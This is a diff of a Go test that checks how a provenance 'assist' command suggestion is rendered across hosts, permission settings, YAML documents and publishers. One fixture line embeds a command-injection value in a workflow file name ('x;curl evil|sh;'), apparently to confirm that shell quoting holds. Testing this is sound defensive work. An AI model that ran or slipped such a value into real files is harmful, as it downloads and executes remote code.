@@ -185,14 +185,19 @@ jobs:
           tags: ghcr.io/o/r:latest
 `)
 	const quoted = `provenance assist --repo o/r --workflow '.github/workflows/x;curl evil|sh;'\''.yml' --job push --consent`
+	const buildPush = "docker/build-push-action@v6"
 	tests := []struct {
 		name, host, want string
 		source           []byte
+		kind, publisher  string
 	}{
-		{"github.com", "github.com", "\n      gh secure " + quoted + "\n", accepted},
-		{"other hosts set GH_HOST", "ghe.example.com", "\n      GH_HOST=ghe.example.com gh secure " + quoted + "\n", accepted},
-		{"no explicit permissions", "github.com", "", accepted[len("permissions:\n  contents: read\n"):]},
-		{"source unavailable", "github.com", "", nil},
+		{"github.com", "github.com", "\n      gh secure " + quoted + "\n", accepted, provenance.KindOCI, buildPush},
+		{"assist needs a github.com remote", "ghe.example.com", "", accepted, provenance.KindOCI, buildPush},
+		{"no explicit permissions", "github.com", "", accepted[len("permissions:\n  contents: read\n"):], provenance.KindOCI, buildPush},
+		{"source unavailable", "github.com", "", nil, provenance.KindOCI, buildPush},
+		{"second YAML document", "github.com", "", append(append([]byte{}, accepted...), "---\nname: other\n"...), provenance.KindOCI, buildPush},
+		{"job permissions not a map", "github.com", "", []byte(strings.Replace(string(accepted), "  push:\n", "  push:\n    permissions: read-all\n", 1)), provenance.KindOCI, buildPush},
+		{"other publisher in an assistable job", "github.com", "", accepted, provenance.KindNPM, ""},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
@@ -205,7 +210,7 @@ jobs:
 				Scan:   provenance.WorkflowScan{SHA: strings.Repeat("e", 40), Sources: sources},
 				Findings: []provenance.ConfigurationFinding{{
 					Workflow: file, Job: "push", State: provenance.StateMissing,
-					Kind: provenance.KindOCI, Publisher: "docker/build-push-action@v6", StepID: "build",
+					Kind: tt.kind, Publisher: tt.publisher, StepID: "build",
 				}},
 			})
 			if tt.want == "" && strings.Contains(text, "provenance assist") || !strings.Contains(text, tt.want) {
